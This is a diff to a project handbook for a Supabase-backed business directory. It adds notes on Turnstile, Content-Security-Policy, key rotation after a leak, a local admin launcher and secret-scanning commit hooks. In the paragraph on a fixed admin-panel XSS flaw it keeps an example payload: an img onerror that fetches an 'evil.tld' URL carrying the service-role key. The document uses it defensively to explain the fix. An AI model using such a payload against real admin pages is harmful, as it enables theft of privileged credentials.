@@ -33,6 +33,8 @@ Current live state (2026-07-29): status `Active` 943 / `No Website` 224 / `Inact
 **Font:** Google Fonts (Michroma — display only; Arial for body)
 **Favicon lookup:** Google Favicon API
 **Analytics:** Cloudflare Web Analytics (automatic mode — zone is Cloudflare-proxied, no code required) + Microsoft Clarity (session recordings/heatmaps, project ID `xr6q4yw2ld`). Clarity snippet is in `index.html`, `about.html`, and every generated `businesses/*.html` page (baked into the `generate-business-pages.js` template, so it survives regeneration) — everything except `admin.html`. Added July 2026.
+**Bot protection:** Cloudflare Turnstile (widget "Website forms", Managed mode, site key `0x4AAAAAAGkviwfohdcA5q0w`, shared with candidatevoice.org) on both submission forms in `index.html`. Browser-side check only; see Section 7.
+**Content-Security-Policy (December 2026):** a `<meta>` policy on `index.html`, `about.html`, `404.html` and both page templates in `generate-business-pages.js`, built from what the live site actually loads: Supabase, Google Fonts, Google favicons (which redirect to `*.gstatic.com`), Clarity (`*.clarity.ms`, `c.bing.com`), Cloudflare Web Analytics (`static.cloudflareinsights.com`, `cloudflareinsights.com`), plus Turnstile (`challenges.cloudflare.com`) on the homepage only. `connect-src` must keep `'self'`: the homepage fetches `businesses/slugs.json`. **Any new outside source must be added to all five policies** or it is silently blocked.
 
 **Supabase credentials (hardcoded in index.html and about.html — intentional):**
 ```
@@ -129,17 +131,14 @@ The_Peoples_Ledger/
 │
 ├── backups/                    # GITIGNORED — DB dumps; contain submitter PII
 │
-└── (stray root files, harmless but undocumented until now)
-    ├── env.example             # Template for .env
-    ├── gitignore              # Leftover download, NOT the real .gitignore
-    ├── checkpoint_ky_minority_businesses.csv   # Old checkpoint, 36 KB
-    ├── First_looks.ipynb       # GITIGNORED personal scratch
-    └── .vscode/settings.json
+├── audit-report.html           # GITIGNORED — private security audit (December 2026)
+├── env.example                 # Template for .env (lists every variable)
+└── First_looks.ipynb           # GITIGNORED personal scratch
 ```
 
 **admin.html is gitignored** — runs locally only through `admin_server.py`, never deployed. Since December 2026 it holds no key: the launcher adds the secret key to each call.
 
-**Gitignoring it is necessary but not sufficient.** It stops the service-role key leaking *through the repo*; it does nothing to stop script *executing inside the page*, and "runs locally" is no protection — the browser rendering admin.html has the key in scope and full network access to Supabase. Until July 2026, `s.business_name` was interpolated raw into `innerHTML` in the submission list (`renderList`) and the detail panel (`selectSubmission`), while every other field already went through `escapeHtml()` via `field()`. Business names come from anonymous submitters through index.html, and the pending list renders on dashboard load — **before** any approve/reject decision — so a business named `<img src=x onerror="fetch('https://evil.tld/?k='+SUPABASE_ADMIN_KEY)">` would exfiltrate the service-role key just from opening the queue. Manual moderation cannot mitigate this: reviewing a submission requires rendering it.
+**Gitignoring it is necessary but not sufficient.** It stops a key leaking *through the repo*; it does nothing to stop script *executing inside the page*, and "runs locally" is no protection. Before December 2026 the browser rendering admin.html had the service-role key in scope; since then it has the launcher's per-launch token instead, which still lets injected script make service-role calls through `admin_server.py`. So the escaping rule below matters exactly as much as before. Until July 2026, `s.business_name` was interpolated raw into `innerHTML` in the submission list (`renderList`) and the detail panel (`selectSubmission`), while every other field already went through `escapeHtml()` via `field()`. Business names come from anonymous submitters through index.html, and the pending list renders on dashboard load — **before** any approve/reject decision — so a business named `<img src=x onerror="fetch('https://evil.tld/?k='+SUPABASE_ADMIN_KEY)">` would exfiltrate the service-role key just from opening the queue. Manual moderation cannot mitigate this: reviewing a submission requires rendering it.
 
 **Fix (July 2026):** both `business_name` sites and the `status` badge (which lands in a `class` attribute) now go through `escapeHtml()`, and `escapeHtml()` was extended to escape `'` and to handle `null`/`undefined`. **Rule going forward: any new `${...}` inside an `innerHTML` template string in admin.html must be wrapped in `escapeHtml()` unless it is a DB-generated integer ID.** Candidate Voice's admin panel had the same defect, more extensively, and was fixed in the same pass.
 
@@ -427,6 +426,7 @@ The entire public-facing product lives here. Features:
 - **Pagination:** 24 records per page, total count from `total_count` field on RPC results
 - **Export:** Full filtered results to CSV or JSON — calls `/rest/v1/businesses` directly with current filters, not the RPC
 - **Submit modal:** Two-tab form — "Add a Business" (full profile) and "Submit a Correction" (business name + free text notes). Both post to `/rest/v1/submissions`
+- **Turnstile on both tabs (December 2026):** widgets `#turnstile-new` and `#turnstile-update`; `submitNew()`/`submitUpdate()` refuse to post without a token and reset the widget after each attempt. The token is not verified server-side, so a script posting directly to `/rest/v1/submissions` with the publishable key still bypasses it. Real enforcement needs an Edge Function that calls Cloudflare's siteverify with the widget's secret key (kept in the Cloudflare dashboard, never in the repo).
 - **Live business count:** Fetched on page load from `businesses` table using `Prefer: count=exact`
 - **Mobile responsive** with hamburger nav drawer
 
@@ -604,7 +604,7 @@ The duplicate `.env` entry looks like the value being swapped by hand depending 
 
 **Fixed July 2026:** all four now read `SUPABASE_SERVICE_ROLE_KEY` explicitly and `raise SystemExit` with a clear message if it is absent, so a missing key fails loudly instead of silently falling back to a key that cannot write. Read-only scripts (`scrape.py`, `prepare.py`, `discover_categories.py`) still use `SUPABASE_KEY` (publishable), which is correct.
 
-**Delete the stale `SUPABASE_KEY=sb_secret_…` line from `.env`.** Nothing reads `SUPABASE_KEY` for writes any more, so it is now only a tripwire.
+**Done:** `.env`'s `SUPABASE_KEY` holds the publishable key, and `SUPABASE_SERVICE_ROLE_KEY` holds the new-style secret key (`sb_secret_…`, since 2026-12-07; the legacy JWT keys are disabled).
 
 **The rule: never share one env var name between a privileged and an unprivileged key.** Name them for the privilege level, not the service. And when an over-broad permission looks deliberate, find what depends on it before assuming it is intentional — here the dependency was a variable-naming bug.
 
@@ -674,7 +674,8 @@ Everything routine goes through `python pipeline/ledger.py <verb>`; `docs/mainte
 | Prepare + auto-settle + flag | `ledger.py prep` | After each scrape |
 | Upload, enrich, regenerate pages | `ledger.py publish` | After review |
 | Reconcile certification lists | Drop downloads into `Minority_Biz_Database_Project/Spreadsheets/<certifier>/`, then `ledger.py certs` (dry run), then `reconcile_certifications.py --apply [--insert-new]` | Quarterly / as agencies refresh |
-| Publish approved submissions | `ledger.py publish-submissions`, then `git push` | After admin.html approvals |
+| Review submissions | `python admin_server.py` (or click the pending alert) | When a submission arrives |
+| Publish approved submissions | `ledger.py publish-submissions`, then `git push` | After admin approvals |
 | Live-table health checks | `ledger.py maintain` (dry run); `--apply` on the individual script | As needed |
 | Fix buyblack URLs | `python pipeline/maintain.py --buyblack` | As needed |
 | Back up the database | `python backup_supabase.py` | Daily (scheduled) + before any schema/RLS/grant change |
@@ -753,9 +754,10 @@ The version on GitHub is the source of truth. If your local copy and the repo di
 - [ ] Does the change add a new industry? Add it to both the DB categorization script AND the HTML filter pills
 - [ ] Does the change affect the `businesses` schema? Update RPC functions too
 - [ ] Does the change affect the submission flow? Test both "Add a Business" and "Submit a Correction" tabs
-- [ ] Does the change affect the admin approval flow? Remember that update submissions require manual DB edits
+- [ ] Does the change affect the admin approval flow? Update submissions auto-apply by exact business name (Section 6); test through `python admin_server.py`
 - [ ] Is admin.html being pushed to GitHub? (It should never be — it's gitignored)
-- [ ] Is `.env` being pushed to GitHub? (It should never be — it's gitignored)
+- [ ] Is `.env` being pushed to GitHub? (It should never be — it's gitignored, and secret-guard refuses any commit or push containing a key)
+- [ ] Does the change load anything from a new outside domain? Add it to all five Content-Security-Policies (Section 2) and check the console for CSP errors
 - [ ] Does a Python script need to be updated? Test with a small batch before running on the full ~1,443 records
 
 ---
@@ -852,6 +854,16 @@ Two related idempotency fixes:
 ---
 
 ## 20. Change Log
+
+### December 2026 (7th) — Leaked keys replaced, admin launcher, CSP, Turnstile, secret-guard
+
+**Keys.** `.env` and `Minority_Biz_Database_Project/Old_KY_Biz_Spreadsheets/.env` were in the first commit (June 2026). History was rewritten later (the old commit survives only in the local `refs/original` backup ref), but the repo is public, so the keys counted as leaked. Replaced on 2026-12-07: Anthropic (old key deleted), SerpApi (regenerated), Supabase service key (new `sb_secret_` key; **legacy JWT keys disabled**, verified: the old service_role key now gets "Legacy API keys are disabled"). The site was unaffected because it already used the `sb_publishable_` key.
+
+**Admin launcher.** Supabase refuses `sb_secret_` keys from browsers, so admin.html can no longer hold a key. New `admin_server.py` serves it on 127.0.0.1:8765 and forwards `/rest/v1/` calls with the key from `.env`, gated by a per-launch token, a Host check and `X-Frame-Options: DENY`. `backup_supabase.py` and `notify_pending.ps1` now read the key from `.env` (the alert sends a non-browser User-Agent, since PowerShell's default "Mozilla/5.0" is refused) and the alert starts the launcher so its click opens the page.
+
+**CSP and Turnstile.** See Section 2. The first CSP (commit 19cfc22) blocked `slugs.json`, the favicon redirects, Clarity and Cloudflare analytics; it was caught in testing and replaced (575c0ab) before anything was pushed. Turnstile went live on both submission forms.
+
+**secret-guard.** Pre-commit and pre-push hooks in every repo on the PC scan for real `.env` values, known key formats, secret-looking assignments and `.env`-type files; a Claude Code hook in `~/.claude/settings.json` blocks `--no-verify`, `git add -A`/`.`/`-f`, `git commit -a` and `core.hooksPath` changes. `audit-report.html` (a private security audit) is gitignored.
 
 ### October 2026 (7th) — Listings without ownership evidence hidden; veteran listings confirmed
 
